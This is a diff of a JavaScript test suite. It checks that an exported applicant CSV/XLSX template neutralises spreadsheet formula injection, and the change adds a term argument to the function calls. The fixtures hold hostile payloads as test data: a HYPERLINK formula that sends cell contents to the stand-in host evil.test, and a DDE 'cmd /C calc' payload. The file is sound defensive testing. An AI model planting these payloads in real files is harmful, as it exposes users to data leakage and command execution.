@@ -77,7 +77,7 @@ describe('csvGuard', () => {
 describe('the exported template', () => {
   it('defuses a formula an applicant typed as their legal name', () => {
     seedNamed('app1', '=HYPERLINK("http://evil.test/"&A1,"CLICK ME")');
-    const csv = buildTemplate('csv').toString('utf8');
+    const csv = buildTemplate('csv', 'fall-2026').toString('utf8');
 
     // The cell must not begin a formula once the quoting is stripped.
     expect(csv).toContain('"\'=HYPERLINK');
@@ -86,21 +86,21 @@ describe('the exported template', () => {
 
   it('defuses the other classic payloads too', () => {
     seedNamed('app1', '@SUM(1+1)*cmd|\' /C calc\'!A0');
-    const csv = buildTemplate('csv').toString('utf8');
+    const csv = buildTemplate('csv', 'fall-2026').toString('utf8');
     expect(csv).not.toMatch(/,"?@SUM/);
   });
 
   // ~1.8% of nanoid ids start with '-', which Excel evaluates and mangles.
   it('protects an app_id that begins with a dash', () => {
     seedNamed('-K9abcdefghijklmnopqr', 'Ada Lovelace');
-    const csv = buildTemplate('csv').toString('utf8');
+    const csv = buildTemplate('csv', 'fall-2026').toString('utf8');
     expect(csv).toContain("'-K9abcdefghijklmnopqr");
   });
 
   it('still round-trips to zero changes with hostile content', () => {
     seedNamed('-K9abcdefghijklmnopqr', '=1+1');
     seedNamed('app2', '+Bobby Tables');
-    const p = previewImport(buildTemplate('csv'), 'offers.csv');
+    const p = previewImport(buildTemplate('csv', 'fall-2026'), 'offers.csv', 'fall-2026');
     expect(p.fatal).toEqual([]);
     expect(p.errorRows).toEqual([]);
     expect(p.changedRows).toEqual([]);
@@ -109,7 +109,7 @@ describe('the exported template', () => {
 
   it('round-trips hostile content through xlsx as well', () => {
     seedNamed('-K9abcdefghijklmnopqr', '=1+1');
-    const p = previewImport(buildTemplate('xlsx'), 'offers.xlsx');
+    const p = previewImport(buildTemplate('xlsx', 'fall-2026'), 'offers.xlsx', 'fall-2026');
     expect(p.errorRows).toEqual([]);
     expect(p.changedRows).toEqual([]);
   });
